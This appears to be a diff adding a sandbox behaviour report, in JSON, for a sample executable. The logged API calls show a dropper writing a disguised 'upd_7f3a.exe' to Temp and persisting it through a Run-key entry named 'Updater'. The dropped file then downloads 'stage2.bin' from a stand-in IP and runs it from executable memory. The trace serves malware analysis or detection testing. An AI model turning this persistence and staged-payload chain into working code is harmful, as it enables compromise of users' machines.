@@ -1,0 +1,30 @@
+{
+  "info": {"id": 1001, "version": "2.5", "category": "file"},
+  "target": {"file": {"name": "sample_a.exe"}},
+  "behavior": {
+    "processes": [
+      {"process_id": 3120, "parent_id": 2780, "process_name": "sample_a.exe", "calls": [
+        {"api": "LdrLoadDll", "category": "system", "arguments": [{"name": "FileName", "value": "kernel32.dll"}], "return": "0x00000000", "id": 0},
+        {"api": "LdrGetProcedureAddress", "category": "system", "arguments": [{"name": "FunctionName", "value": "GetTempPathW"}], "return": "0x00000000", "id": 1},
+        {"api": "GetTempPathW", "category": "filesystem", "arguments": [{"name": "Path", "value": "C:\\Users\\user\\AppData\\Local\\Temp\\"}], "return": "0x00000022", "id": 2},
+        {"api": "NtCreateFile", "category": "filesystem", "arguments": [{"name": "FileName", "value": "C:\\Users\\user\\AppData\\Local\\Temp\\upd_7f3a.exe"}, {"name": "DesiredAccess", "value": "0x40100080"}], "return": "0x00000000", "id": 3},
+        {"api": "NtWriteFile", "category": "filesystem", "arguments": [{"name": "FileHandle", "value": "0x000001f4"}, {"name": "Length", "value": "212992"}], "return": "0x00000000", "id": 4},
+        {"api": "NtWriteFile", "category": "filesystem", "arguments": [{"name": "FileHandle", "value": "0x000001f4"}, {"name": "Length", "value": "65536"}], "return": "0x00000000", "id": 5},
+        {"api": "NtClose", "category": "system", "arguments": [{"name": "Handle", "value": "0x000001f4"}], "return": "0x00000000", "id": 6},
+        {"api": "RegOpenKeyExW", "category": "registry", "arguments": [{"name": "FullName", "value": "HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"}], "return": "0x00000000", "id": 7},
+        {"api": "RegSetValueExW", "category": "registry", "arguments": [{"name": "ValueName", "value": "Updater"}, {"name": "Buffer", "value": "C:\\Users\\user\\AppData\\Local\\Temp\\upd_7f3a.exe"}], "return": "0x00000000", "id": 8},
+        {"api": "CreateProcessInternalW", "category": "process", "arguments": [{"name": "ApplicationName", "value": "C:\\Users\\user\\AppData\\Local\\Temp\\upd_7f3a.exe"}, {"name": "CreationFlags", "value": "0x00000004"}], "return": "1", "id": 9},
+        {"api": "NtResumeThread", "category": "threading", "arguments": [{"name": "ThreadHandle", "value": "0x00000204"}], "return": "0x00000000", "id": 10},
+        {"api": "NtTerminateProcess", "category": "process", "arguments": [{"name": "ProcessHandle", "value": "0xffffffff"}], "return": "0x00000000", "id": 11}
+      ]},
+      {"process_id": 3344, "parent_id": 3120, "process_name": "upd_7f3a.exe", "calls": [
+        {"api": "LdrLoadDll", "category": "system", "arguments": [{"name": "FileName", "value": "wininet.dll"}], "return": "0x00000000", "id": 0},
+        {"api": "InternetOpenW", "category": "network", "arguments": [{"name": "Agent", "value": "Mozilla/5.0"}], "return": "0x00cc0004", "id": 1},
+        {"api": "InternetOpenUrlW", "category": "network", "arguments": [{"name": "URL", "value": "http://198.51.100.23/p/stage2.bin"}], "return": "0x00cc0008", "id": 2},
+        {"api": "InternetReadFile", "category": "network", "arguments": [{"name": "Handle", "value": "0x00cc0008"}], "return": "1", "id": 3},
+        {"api": "NtAllocateVirtualMemory", "category": "memory", "arguments": [{"name": "Protection", "value": "0x00000040", "pretty_value": "PAGE_EXECUTE_READWRITE"}], "return": "0x00000000", "id": 4},
+        {"api": "NtCreateThreadEx", "category": "threading", "arguments": [{"name": "ProcessHandle", "value": "0xffffffff"}], "return": "0x00000000", "id": 5}
+      ]}
+    ]
+  }
+}
